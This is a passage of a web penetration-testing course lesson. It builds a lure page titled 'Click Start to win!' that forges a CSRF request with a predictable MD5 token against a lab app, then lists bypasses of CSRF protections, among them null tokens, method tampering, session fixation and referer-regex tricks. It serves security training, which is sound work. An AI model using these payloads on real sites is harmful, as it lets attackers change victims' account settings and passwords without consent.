+<p>When assessing how robust a CSRF token generation mechanism is, make sure you spend a small amount of time trying to come up with the CSRF token generation mechanism. It can be as easy as <code>md5(username)</code>, <code>sha1(username)</code>, <code>md5(current date + username)</code> etc. Please note that you should not spend much time on this, but it is worth a shot.</p>
+<p>Now that we know how the CSRF token for this action is generated let us see how we can attack other users through CSRF.</p>
+<p>Find below the malicious page. Save it as <code>press_start_2_win.html</code></p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-meta">&lt;!DOCTYPE <span class="hljs-keyword">html</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">html</span> <span class="hljs-attr">lang</span>=<span class="hljs-string">"en"</span>&gt;</span>
+
+<span class="hljs-tag">&lt;<span class="hljs-name">head</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">charset</span>=<span class="hljs-string">"UTF-8"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">http-equiv</span>=<span class="hljs-string">"X-UA-Compatible"</span> <span class="hljs-attr">content</span>=<span class="hljs-string">"IE=edge"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"viewport"</span> <span class="hljs-attr">content</span>=<span class="hljs-string">"width=device-width, initial-scale=1.0"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">name</span>=<span class="hljs-string">"referrer"</span> <span class="hljs-attr">content</span>=<span class="hljs-string">"never"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">title</span>&gt;</span>Proof-of-concept<span class="hljs-tag">&lt;/<span class="hljs-name">title</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">link</span> <span class="hljs-attr">rel</span>=<span class="hljs-string">"stylesheet"</span> <span class="hljs-attr">href</span>=<span class="hljs-string">"styles.css"</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">"./md5.min.js"</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">head</span>&gt;</span>
+
+<span class="hljs-tag">&lt;<span class="hljs-name">body</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">h1</span>&gt;</span> Click Start to win!<span class="hljs-tag">&lt;/<span class="hljs-name">h1</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">button</span> <span class="hljs-attr">class</span>=<span class="hljs-string">"button"</span> <span class="hljs-attr">onclick</span>=<span class="hljs-string">"trigger()"</span>&gt;</span>Start!<span class="hljs-tag">&lt;/<span class="hljs-name">button</span>&gt;</span>
+
+    <span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+        <span class="hljs-keyword">let</span> host = <span class="hljs-string">'http://csrf.htb.net'</span>
+
+        <span class="hljs-keyword">function</span> <span class="hljs-title function_">trigger</span>(<span class="hljs-params"></span>){
+            <span class="hljs-comment">// Creating/Refreshing the token in server side.</span>
+            <span class="hljs-variable language_">window</span>.<span class="hljs-title function_">open</span>(<span class="hljs-string">`<span class="hljs-subst">${host}</span>/app/change-visibility`</span>)
+            <span class="hljs-variable language_">window</span>.<span class="hljs-built_in">setTimeout</span>(startPoc, <span class="hljs-number">2000</span>)
+        }
+
+        <span class="hljs-keyword">function</span> <span class="hljs-title function_">startPoc</span>(<span class="hljs-params"></span>) {
+            <span class="hljs-comment">// Setting the username</span>
+            <span class="hljs-keyword">let</span> hash = <span class="hljs-title function_">md5</span>(<span class="hljs-string">"crazygorilla983"</span>)
+
+            <span class="hljs-variable language_">window</span>.<span class="hljs-property">location</span> = <span class="hljs-string">`<span class="hljs-subst">${host}</span>/app/change-visibility/confirm?csrf=<span class="hljs-subst">${hash}</span>&amp;action=change`</span>
+        }
+    </span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">html</span>&gt;</span>
+</code></pre></div><p>For your malicious page to have MD5-hashing functionality, save the below as <code>md5.min.js</code> and place it in the directory where the malicious page resides.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">!<span class="hljs-keyword">function</span>(<span class="hljs-params">n</span>){<span class="hljs-string">"use strict"</span>;<span class="hljs-keyword">function</span> <span class="hljs-title function_">d</span>(<span class="hljs-params">n,t</span>){<span class="hljs-keyword">var</span> r=(<span class="hljs-number">65535</span>&amp;n)+(<span class="hljs-number">65535</span>&amp;t);<span class="hljs-keyword">return</span>(n&gt;&gt;<span class="hljs-number">16</span>)+(t&gt;&gt;<span class="hljs-number">16</span>)+(r&gt;&gt;<span class="hljs-number">16</span>)&lt;&lt;<span class="hljs-number">16</span>|<span class="hljs-number">65535</span>&amp;r}<span class="hljs-keyword">function</span> <span class="hljs-title function_">f</span>(<span class="hljs-params">n,t,r,e,o,u</span>){<span class="hljs-keyword">return</span> <span class="hljs-title function_">d</span>((u=<span class="hljs-title function_">d</span>(<span class="hljs-title function_">d</span>(t,n),<span class="hljs-title function_">d</span>(e,u)))&lt;&lt;o|u&gt;&gt;&gt;<span class="hljs-number">32</span>-o,r)}<span class="hljs-keyword">function</span> <span class="hljs-title function_">l</span>(<span class="hljs-params">n,t,r,e,o,u,c</span>){<span class="hljs-keyword">return</span> <span class="hljs-title function_">f</span>(t&amp;r|~t&amp;e,n,t,o,u,c)}<span class="hljs-keyword">function</span> <span class="hljs-title function_">g</span>(<span class="hljs-params">n,t,r,e,o,u,c</span>){<span class="hljs-keyword">return</span> <span class="hljs-title function_">f</span>(t&amp;e|r&amp;~e,n,t,o,u,c)}<span class="hljs-keyword">function</span> <span class="hljs-title function_">v</span>(<span class="hljs-params">n,t,r,e,o,u,c</span>){<span class="hljs-keyword">return</span> <span class="hljs-title function_">f</span>(t^r^e,n,t,o,u,c)}<span class="hljs-keyword">function</span> <span class="hljs-title function_">m</span>(<span class="hljs-params">n,t,r,e,o,u,c</span>){<span class="hljs-keyword">return</span> <span class="hljs-title function_">f</span>(r^(t|~e),n,t,o,u,c)}<span class="hljs-keyword">function</span> <span class="hljs-title function_">c</span>(<span class="hljs-params">n,t</span>){<span class="hljs-keyword">var</span> r,e,o,u;n[t&gt;&gt;<span class="hljs-number">5</span>]|=<span class="hljs-number">128</span>&lt;&lt;t%<span class="hljs-number">32</span>,n[<span class="hljs-number">14</span>+(t+<span class="hljs-number">64</span>&gt;&gt;&gt;<span class="hljs-number">9</span>&lt;&lt;<span class="hljs-number">4</span>)]=t;<span class="hljs-keyword">for</span>(<span class="hljs-keyword">var</span> c=<span class="hljs-number">1732584193</span>,f=-<span class="hljs-number">271733879</span>,i=-<span class="hljs-number">1732584194</span>,a=<span class="hljs-number">271733878</span>,h=<span class="hljs-number">0</span>;h&lt;n.<span class="hljs-property">length</span>;h+=<span class="hljs-number">16</span>)c=<span class="hljs-title function_">l</span>(r=c,e=f,o=i,u=a,n[h],<span class="hljs-number">7</span>,-<span class="hljs-number">680876936</span>),a=<span class="hljs-title function_">l</span>(a,c,f,i,n[h+<span class="hljs-number">1</span>],<span class="hljs-number">12</span>,-<span class="hljs-number">389564586</span>),i=<span class="hljs-title function_">l</span>(i,a,c,f,n[h+<span class="hljs-number">2</span>],<span class="hljs-number">17</span>,<span class="hljs-number">606105819</span>),f=<span class="hljs-title function_">l</span>(f,i,a,c,n[h+<span class="hljs-number">3</span>],<span class="hljs-number">22</span>,-<span class="hljs-number">1044525330</span>),c=<span class="hljs-title function_">l</span>(c,f,i,a,n[h+<span class="hljs-number">4</span>],<span class="hljs-number">7</span>,-<span class="hljs-number">176418897</span>),a=<span class="hljs-title function_">l</span>(a,c,f,i,n[h+<span class="hljs-number">5</span>],<span class="hljs-number">12</span>,<span class="hljs-number">1200080426</span>),i=<span class="hljs-title function_">l</span>(i,a,c,f,n[h+<span class="hljs-number">6</span>],<span class="hljs-number">17</span>,-<span class="hljs-number">1473231341</span>),f=<span class="hljs-title function_">l</span>(f,i,a,c,n[h+<span class="hljs-number">7</span>],<span class="hljs-number">22</span>,-<span class="hljs-number">45705983</span>),c=<span class="hljs-title function_">l</span>(c,f,i,a,n[h+<span class="hljs-number">8</span>],<span class="hljs-number">7</span>,<span class="hljs-number">1770035416</span>),a=<span class="hljs-title function_">l</span>(a,c,f,i,n[h+<span class="hljs-number">9</span>],<span class="hljs-number">12</span>,-<span class="hljs-number">1958414417</span>),i=<span class="hljs-title function_">l</span>(i,a,c,f,n[h+<span class="hljs-number">10</span>],<span class="hljs-number">17</span>,-<span class="hljs-number">42063</span>),f=<span class="hljs-title function_">l</span>(f,i,a,c,n[h+<span class="hljs-number">11</span>],<span class="hljs-number">22</span>,-<span class="hljs-number">1990404162</span>),c=<span class="hljs-title function_">l</span>(c,f,i,a,n[h+<span class="hljs-number">12</span>],<span class="hljs-number">7</span>,<span class="hljs-number">1804603682</span>),a=<span class="hljs-title function_">l</span>(a,c,f,i,n[h+<span class="hljs-number">13</span>],<span class="hljs-number">12</span>,-<span class="hljs-number">40341101</span>),i=<span class="hljs-title function_">l</span>(i,a,c,f,n[h+<span class="hljs-number">14</span>],<span class="hljs-number">17</span>,-<span class="hljs-number">1502002290</span>),c=<span class="hljs-title function_">g</span>(c,f=<span class="hljs-title function_">l</span>(f,i,a,c,n[h+<span class="hljs-number">15</span>],<span class="hljs-number">22</span>,<span class="hljs-number">1236535329</span>),i,a,n[h+<span class="hljs-number">1</span>],<span class="hljs-number">5</span>,-<span class="hljs-number">165796510</span>),a=<span class="hljs-title function_">g</span>(a,c,f,i,n[h+<span class="hljs-number">6</span>],<span class="hljs-number">9</span>,-<span class="hljs-number">1069501632</span>),i=<span class="hljs-title function_">g</span>(i,a,c,f,n[h+<span class="hljs-number">11</span>],<span class="hljs-number">14</span>,<span class="hljs-number">643717713</span>),f=<span class="hljs-title function_">g</span>(f,i,a,c,n[h],<span class="hljs-number">20</span>,-<span class="hljs-number">373897302</span>),c=<span class="hljs-title function_">g</span>(c,f,i,a,n[h+<span class="hljs-number">5</span>],<span class="hljs-number">5</span>,-<span class="hljs-number">701558691</span>),a=<span class="hljs-title function_">g</span>(a,c,f,i,n[h+<span class="hljs-number">10</span>],<span class="hljs-number">9</span>,<span class="hljs-number">38016083</span>),i=<span class="hljs-title function_">g</span>(i,a,c,f,n[h+<span class="hljs-number">15</span>],<span class="hljs-number">14</span>,-<span class="hljs-number">660478335</span>),f=<span class="hljs-title function_">g</span>(f,i,a,c,n[h+<span class="hljs-number">4</span>],<span class="hljs-number">20</span>,-<span class="hljs-number">405537848</span>),c=<span class="hljs-title function_">g</span>(c,f,i,a,n[h+<span class="hljs-number">9</span>],<span class="hljs-number">5</span>,<span class="hljs-number">568446438</span>),a=<span class="hljs-title function_">g</span>(a,c,f,i,n[h+<span class="hljs-number">14</span>],<span class="hljs-number">9</span>,-<span class="hljs-number">1019803690</span>),i=<span class="hljs-title function_">g</span>(i,a,c,f,n[h+<span class="hljs-number">3</span>],<span class="hljs-number">14</span>,-<span class="hljs-number">187363961</span>),f=<span class="hljs-title function_">g</span>(f,i,a,c,n[h+<span class="hljs-number">8</span>],<span class="hljs-number">20</span>,<span class="hljs-number">1163531501</span>),c=<span class="hljs-title function_">g</span>(c,f,i,a,n[h+<span class="hljs-number">13</span>],<span class="hljs-number">5</span>,-<span class="hljs-number">1444681467</span>),a=<span class="hljs-title function_">g</span>(a,c,f,i,n[h+<span class="hljs-number">2</span>],<span class="hljs-number">9</span>,-<span class="hljs-number">51403784</span>),i=<span class="hljs-title function_">g</span>(i,a,c,f,n[h+<span class="hljs-number">7</span>],<span class="hljs-number">14</span>,<span class="hljs-number">1735328473</span>),c=<span class="hljs-title function_">v</span>(c,f=<span class="hljs-title function_">g</span>(f,i,a,c,n[h+<span class="hljs-number">12</span>],<span class="hljs-number">20</span>,-<span class="hljs-number">1926607734</span>),i,a,n[h+<span class="hljs-number">5</span>],<span class="hljs-number">4</span>,-<span class="hljs-number">378558</span>),a=<span class="hljs-title function_">v</span>(a,c,f,i,n[h+<span class="hljs-number">8</span>],<span class="hljs-number">11</span>,-<span class="hljs-number">2022574463</span>),i=<span class="hljs-title function_">v</span>(i,a,c,f,n[h+<span class="hljs-number">11</span>],<span class="hljs-number">16</span>,<span class="hljs-number">1839030562</span>),f=<span class="hljs-title function_">v</span>(f,i,a,c,n[h+<span class="hljs-number">14</span>],<span class="hljs-number">23</span>,-<span class="hljs-number">35309556</span>),c=<span class="hljs-title function_">v</span>(c,f,i,a,n[h+<span class="hljs-number">1</span>],<span class="hljs-number">4</span>,-<span class="hljs-number">1530992060</span>),a=<span class="hljs-title function_">v</span>(a,c,f,i,n[h+<span class="hljs-number">4</span>],<span class="hljs-number">11</span>,<span class="hljs-number">1272893353</span>),i=<span class="hljs-title function_">v</span>(i,a,c,f,n[h+<span class="hljs-number">7</span>],<span class="hljs-number">16</span>,-<span class="hljs-number">155497632</span>),f=<span class="hljs-title function_">v</span>(f,i,a,c,n[h+<span class="hljs-number">10</span>],<span class="hljs-number">23</span>,-<span class="hljs-number">1094730640</span>),c=<span class="hljs-title function_">v</span>(c,f,i,a,n[h+<span class="hljs-number">13</span>],<span class="hljs-number">4</span>,<span class="hljs-number">681279174</span>),a=<span class="hljs-title function_">v</span>(a,c,f,i,n[h],<span class="hljs-number">11</span>,-<span class="hljs-number">358537222</span>),i=<span class="hljs-title function_">v</span>(i,a,c,f,n[h+<span class="hljs-number">3</span>],<span class="hljs-number">16</span>,-<span class="hljs-number">722521979</span>),f=<span class="hljs-title function_">v</span>(f,i,a,c,n[h+<span class="hljs-number">6</span>],<span class="hljs-number">23</span>,<span class="hljs-number">76029189</span>),c=<span class="hljs-title function_">v</span>(c,f,i,a,n[h+<span class="hljs-number">9</span>],<span class="hljs-number">4</span>,-<span class="hljs-number">640364487</span>),a=<span class="hljs-title function_">v</span>(a,c,f,i,n[h+<span class="hljs-number">12</span>],<span class="hljs-number">11</span>,-<span class="hljs-number">421815835</span>),i=<span class="hljs-title function_">v</span>(i,a,c,f,n[h+<span class="hljs-number">15</span>],<span class="hljs-number">16</span>,<span class="hljs-number">530742520</span>),c=<span class="hljs-title function_">m</span>(c,f=<span class="hljs-title function_">v</span>(f,i,a,c,n[h+<span class="hljs-number">2</span>],<span class="hljs-number">23</span>,-<span class="hljs-number">995338651</span>),i,a,n[h],<span class="hljs-number">6</span>,-<span class="hljs-number">198630844</span>),a=<span class="hljs-title function_">m</span>(a,c,f,i,n[h+<span class="hljs-number">7</span>],<span class="hljs-number">10</span>,<span class="hljs-number">1126891415</span>),i=<span class="hljs-title function_">m</span>(i,a,c,f,n[h+<span class="hljs-number">14</span>],<span class="hljs-number">15</span>,-<span class="hljs-number">1416354905</span>),f=<span class="hljs-title function_">m</span>(f,i,a,c,n[h+<span class="hljs-number">5</span>],<span class="hljs-number">21</span>,-<span class="hljs-number">57434055</span>),c=<span class="hljs-title function_">m</span>(c,f,i,a,n[h+<span class="hljs-number">12</span>],<span class="hljs-number">6</span>,<span class="hljs-number">1700485571</span>),a=<span class="hljs-title function_">m</span>(a,c,f,i,n[h+<span class="hljs-number">3</span>],<span class="hljs-number">10</span>,-<span class="hljs-number">1894986606</span>),i=<span class="hljs-title function_">m</span>(i,a,c,f,n[h+<span class="hljs-number">10</span>],<span class="hljs-number">15</span>,-<span class="hljs-number">1051523</span>),f=<span class="hljs-title function_">m</span>(f,i,a,c,n[h+<span class="hljs-number">1</span>],<span class="hljs-number">21</span>,-<span class="hljs-number">2054922799</span>),c=<span class="hljs-title function_">m</span>(c,f,i,a,n[h+<span class="hljs-number">8</span>],<span class="hljs-number">6</span>,<span class="hljs-number">1873313359</span>),a=<span class="hljs-title function_">m</span>(a,c,f,i,n[h+<span class="hljs-number">15</span>],<span class="hljs-number">10</span>,-<span class="hljs-number">30611744</span>),i=<span class="hljs-title function_">m</span>(i,a,c,f,n[h+<span class="hljs-number">6</span>],<span class="hljs-number">15</span>,-<span class="hljs-number">1560198380</span>),f=<span class="hljs-title function_">m</span>(f,i,a,c,n[h+<span class="hljs-number">13</span>],<span class="hljs-number">21</span>,<span class="hljs-number">1309151649</span>),c=<span class="hljs-title function_">m</span>(c,f,i,a,n[h+<span class="hljs-number">4</span>],<span class="hljs-number">6</span>,-<span class="hljs-number">145523070</span>),a=<span class="hljs-title function_">m</span>(a,c,f,i,n[h+<span class="hljs-number">11</span>],<span class="hljs-number">10</span>,-<span class="hljs-number">1120210379</span>),i=<span class="hljs-title function_">m</span>(i,a,c,f,n[h+<span class="hljs-number">2</span>],<span class="hljs-number">15</span>,<span class="hljs-number">718787259</span>),f=<span class="hljs-title function_">m</span>(f,i,a,c,n[h+<span class="hljs-number">9</span>],<span class="hljs-number">21</span>,-<span class="hljs-number">343485551</span>),c=<span class="hljs-title function_">d</span>(c,r),f=<span class="hljs-title function_">d</span>(f,e),i=<span class="hljs-title function_">d</span>(i,o),a=<span class="hljs-title function_">d</span>(a,u);<span class="hljs-keyword">return</span>[c,f,i,a]}<span class="hljs-keyword">function</span> <span class="hljs-title function_">i</span>(<span class="hljs-params">n</span>){<span class="hljs-keyword">for</span>(<span class="hljs-keyword">var</span> t=<span class="hljs-string">""</span>,r=<span class="hljs-number">32</span>*n.<span class="hljs-property">length</span>,e=<span class="hljs-number">0</span>;e&lt;r;e+=<span class="hljs-number">8</span>)t+=<span class="hljs-title class_">String</span>.<span class="hljs-title function_">fromCharCode</span>(n[e&gt;&gt;<span class="hljs-number">5</span>]&gt;&gt;&gt;e%<span class="hljs-number">32</span>&amp;<span class="hljs-number">255</span>);<span class="hljs-keyword">return</span> t}<span class="hljs-keyword">function</span> <span class="hljs-title function_">a</span>(<span class="hljs-params">n</span>){<span class="hljs-keyword">var</span> t=[];<span class="hljs-keyword">for</span>(t[(n.<span class="hljs-property">length</span>&gt;&gt;<span class="hljs-number">2</span>)-<span class="hljs-number">1</span>]=<span class="hljs-keyword">void</span> <span class="hljs-number">0</span>,e=<span class="hljs-number">0</span>;e&lt;t.<span class="hljs-property">length</span>;e+=<span class="hljs-number">1</span>)t[e]=<span class="hljs-number">0</span>;<span class="hljs-keyword">for</span>(<span class="hljs-keyword">var</span> r=<span class="hljs-number">8</span>*n.<span class="hljs-property">length</span>,e=<span class="hljs-number">0</span>;e&lt;r;e+=<span class="hljs-number">8</span>)t[e&gt;&gt;<span class="hljs-number">5</span>]|=(<span class="hljs-number">255</span>&amp;n.<span class="hljs-title function_">charCodeAt</span>(e/<span class="hljs-number">8</span>))&lt;&lt;e%<span class="hljs-number">32</span>;<span class="hljs-keyword">return</span> t}<span class="hljs-keyword">function</span> <span class="hljs-title function_">e</span>(<span class="hljs-params">n</span>){<span class="hljs-keyword">for</span>(<span class="hljs-keyword">var</span> t,r=<span class="hljs-string">"0123456789abcdef"</span>,e=<span class="hljs-string">""</span>,o=<span class="hljs-number">0</span>;o&lt;n.<span class="hljs-property">length</span>;o+=<span class="hljs-number">1</span>)t=n.<span class="hljs-title function_">charCodeAt</span>(o),e+=r.<span class="hljs-title function_">charAt</span>(t&gt;&gt;&gt;<span class="hljs-number">4</span>&amp;<span class="hljs-number">15</span>)+r.<span class="hljs-title function_">charAt</span>(<span class="hljs-number">15</span>&amp;t);<span class="hljs-keyword">return</span> e}<span class="hljs-keyword">function</span> <span class="hljs-title function_">r</span>(<span class="hljs-params">n</span>){<span class="hljs-keyword">return</span> <span class="hljs-built_in">unescape</span>(<span class="hljs-built_in">encodeURIComponent</span>(n))}<span class="hljs-keyword">function</span> <span class="hljs-title function_">o</span>(<span class="hljs-params">n</span>){<span class="hljs-keyword">return</span> <span class="hljs-title function_">i</span>(<span class="hljs-title function_">c</span>(<span class="hljs-title function_">a</span>(n=<span class="hljs-title function_">r</span>(n)),<span class="hljs-number">8</span>*n.<span class="hljs-property">length</span>))}<span class="hljs-keyword">function</span> <span class="hljs-title function_">u</span>(<span class="hljs-params">n,t</span>){<span class="hljs-keyword">return</span> <span class="hljs-keyword">function</span>(<span class="hljs-params">n,t</span>){<span class="hljs-keyword">var</span> r,e=<span class="hljs-title function_">a</span>(n),o=[],u=[];<span class="hljs-keyword">for</span>(o[<span class="hljs-number">15</span>]=u[<span class="hljs-number">15</span>]=<span class="hljs-keyword">void</span> <span class="hljs-number">0</span>,<span class="hljs-number">16</span>&lt;e.<span class="hljs-property">length</span>&amp;&amp;(e=<span class="hljs-title function_">c</span>(e,<span class="hljs-number">8</span>*n.<span class="hljs-property">length</span>)),r=<span class="hljs-number">0</span>;r&lt;<span class="hljs-number">16</span>;r+=<span class="hljs-number">1</span>)o[r]=<span class="hljs-number">909522486</span>^e[r],u[r]=<span class="hljs-number">1549556828</span>^e[r];<span class="hljs-keyword">return</span> t=<span class="hljs-title function_">c</span>(o.<span class="hljs-title function_">concat</span>(<span class="hljs-title function_">a</span>(t)),<span class="hljs-number">512</span>+<span class="hljs-number">8</span>*t.<span class="hljs-property">length</span>),<span class="hljs-title function_">i</span>(<span class="hljs-title function_">c</span>(u.<span class="hljs-title function_">concat</span>(t),<span class="hljs-number">640</span>))}(<span class="hljs-title function_">r</span>(n),<span class="hljs-title function_">r</span>(t))}<span class="hljs-keyword">function</span> <span class="hljs-title function_">t</span>(<span class="hljs-params">n,t,r</span>){<span class="hljs-keyword">return</span> t?r?<span class="hljs-title function_">u</span>(t,n):<span class="hljs-title function_">e</span>(<span class="hljs-title function_">u</span>(t,n)):r?<span class="hljs-title function_">o</span>(n):<span class="hljs-title function_">e</span>(<span class="hljs-title function_">o</span>(n))}<span class="hljs-string">"function"</span>==<span class="hljs-keyword">typeof</span> define&amp;&amp;define.<span class="hljs-property">amd</span>?<span class="hljs-title function_">define</span>(<span class="hljs-keyword">function</span>(<span class="hljs-params"></span>){<span class="hljs-keyword">return</span> t}):<span class="hljs-string">"object"</span>==<span class="hljs-keyword">typeof</span> <span class="hljs-variable language_">module</span>&amp;&amp;<span class="hljs-variable language_">module</span>.<span class="hljs-property">exports</span>?<span class="hljs-variable language_">module</span>.<span class="hljs-property">exports</span>=<span class="hljs-attr">t</span>:n.<span class="hljs-property">md5</span>=t}(<span class="hljs-variable language_">this</span>);
+<span class="hljs-comment">//# sourceMappingURL=md5.min.js.map</span>
+</code></pre></div><p>We can serve the page and JavaScript code above from our attacking machine as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python -m http.server 1337
+Serving HTTP on 0.0.0.0 port 1337 (http://0.0.0.0:1337/) ...
+</code></pre></div><p>Open a <code>New Private Window</code>, navigate to <code>http://csrf.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: crazygorilla983</li>
+<li>Password: pisces</li>
+</ul>
+<p>This account will play the role of the victim. As you can see, Ela Stienen's profile is not public. Let us try to make it public through a CSRF attack.</p>
+<p>While still logged in as Ela Stienen, open a new tab and visit the page you are serving from your attacking machine <code>http://&lt;VPN/TUN Adapter IP&gt;:1337/press_start_2_win.html</code>.</p>
+<p><img class="md-image" src="../../assets/media/09/093ebaf579573c27.webp" alt="Browser window with text 'Click Start to win!' and a 'Start!' button." width="1082" height="412" loading="lazy" decoding="async" data-full="../../assets/media/09/093ebaf579573c27.webp" data-caption="Browser window with text 'Click Start to win!' and a 'Start!' button."></p>
+<p>Now press "Start!". You will notice that when Ela Stienen presses "Start," her profile will become public!</p>
+<p><img class="md-image" src="../../assets/media/98/98df9bc91d04dcf3.webp" alt="Profile card of Ela Stienen with contact details and action buttons." width="1512" height="1376" loading="lazy" decoding="async" data-full="../../assets/media/98/98df9bc91d04dcf3.webp" data-caption="Profile card of Ela Stienen with contact details and action buttons."></p>
+<p>The following section will focus on some possible CSRF protection bypasses that you should try during web application penetration tests or bug bounty hunting.</p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Additional CSRF Protection Bypasses<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Even though diving deeper into CSRF protection bypasses is out of this module's scope, find below some approaches that may prove helpful during engagements or bug bounty hunting.</p>
+<h2 id="section-11-h2-1" class="anchored">Null Value</h2>
+<hr>
+<p>You can try making the CSRF token a null value (empty), for example:</p>
+<p><code>CSRF-Token:</code></p>
+<p>This may work because sometimes, the check is only looking for the header, and it does not validate the token value. In such cases, we can craft our cross-site requests using a null CSRF token, as long as the header is provided in the request.</p>
+<h2 id="section-11-h2-2" class="anchored">Random CSRF Token</h2>
+<hr>
+<p>Setting the CSRF token value to the same length as the original CSRF token but with a different/random value may also bypass some anti-CSRF protection that validates if the token has a value and the length of that value. For example, if the CSRF-Token were 32-bytes long, we would re-create a 32-byte token.</p>
+<p>Real:</p>
+<p><code>CSRF-Token: 9cfffd9e8e78bd68975e295d1b3d3331</code></p>
+<p>Fake:</p>
+<p><code>CSRF-Token: 9cfffl3dj3837dfkj3j387fjcxmfjfd3</code></p>
+<h2 id="section-11-h2-3" class="anchored">Use Another Session’s CSRF Token</h2>
+<hr>
+<p>Another anti-CSRF protection bypass is using the same CSRF token across accounts. This may work in applications that do not validate if the CSRF token is tied to a specific account or not and only check if the token is algorithmically correct.</p>
+<p>Create two accounts and log into the first account. Generate a request and capture the CSRF token. Copy the token's value, for example, <code>CSRF-Token=9cfffd9e8e78bd68975e295d1b3d3331</code>.</p>
+<p>Log into the second account and change the value of <em>CSRF-Token</em> to <code>9cfffd9e8e78bd68975e295d1b3d3331</code> while issuing the same (or a different) request. If the request is issued successfully, we can successfully execute CSRF attacks using a token generated through our account that is considered valid across multiple accounts.</p>
+<h2 id="section-11-h2-4" class="anchored">Request Method Tampering</h2>
+<hr>
+<p>To bypass anti-CSRF protections, we can try changing the request method. From <em>POST</em> to <em>GET</em> and vice versa.</p>
+<p>For example, if the application is using POST, try changing it to GET:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http">POST /change_password
+POST body:
+new_password=pwned&amp;confirm_new=pwned
+</code></pre></div><div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http">GET /change_password?new_password=pwned&amp;confirm_new=pwned
+</code></pre></div><p>Unexpected requests may be served without the need for a CSRF token.</p>
+<h2 id="section-11-h2-5" class="anchored">Delete the CSRF token parameter or send a blank token</h2>
+<hr>
+<p>Not sending a token works fairly often because of the following common application logic mistake. Applications sometimes only check the token's validity if the token exists or if the token parameter is not blank.</p>
+<p>Real Request:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http">POST /change_password
+POST body:
+new_password=qwerty&amp;csrf_token=9cfffd9e8e78bd68975e295d1b3d3331
+</code></pre></div><p>Try:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http">POST /change_password
+POST body:
+new_password=qwerty
+</code></pre></div><p>Or:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http">POST /change_password
+POST body:
+new_password=qwerty&amp;csrf_token=
+</code></pre></div><h2 id="section-11-h2-6" class="anchored">Session Fixation &gt; CSRF</h2>
+<hr>
+<p>Sometimes, sites use something called a double-submit cookie as a defense against CSRF. This means that the sent request will contain the same random token both as a cookie and as a request parameter, and the server checks if the two values are equal. If the values are equal, the request is considered legitimate.</p>
+<p>If the double-submit cookie is used as the defense mechanism, the application is probably not keeping the valid token on the server-side. It has no way of knowing if any token it receives is legitimate and merely checks that the token in the cookie and the token in the request body are the same.</p>
+<p>If this is the case and a session fixation vulnerability exists, an attacker could perform a successful CSRF attack as follows:</p>
+<p>Steps:</p>
+<ol>
+<li>Session fixation</li>
+<li>Execute CSRF with the following request:</li>
+</ol>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http">POST /change_password
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>CSRF-Token=fixed_token;
+POST body:
+new_password=pwned&amp;CSRF-Token=fixed_token
+</code></pre></div><h2 id="section-11-h2-7" class="anchored">Anti-CSRF Protection via the Referer Header</h2>
+<hr>
+<p>If an application is using the referer header as an anti-CSRF mechanism, you can try removing the referer header. Add the following meta tag to your page hosting your CSRF script.</p>
+<p><code>&lt;meta name="referrer" content="no-referrer"&gt;</code></p>
+<h2 id="section-11-h2-8" class="anchored">Bypass the Regex</h2>
+<hr>
+<p>Sometimes the Referer has a whitelist regex or a regex that allows one specific domain.</p>
+<p>Let us suppose that the Referer Header is checking for <em>google.com</em>. We could try something like <code>www.google.com.pwned.m3</code>, which may bypass the regex! If it uses its own domain (<code>target.com</code>) as a whitelist, try using the target domain as follows <code>www.target.com.pwned.m3</code>.</p>
+<p>You can try some of the following as well:</p>
+<p><code>www.pwned.m3?www.target.com</code> or <code>www.pwned.m3/www.target.com</code></p>
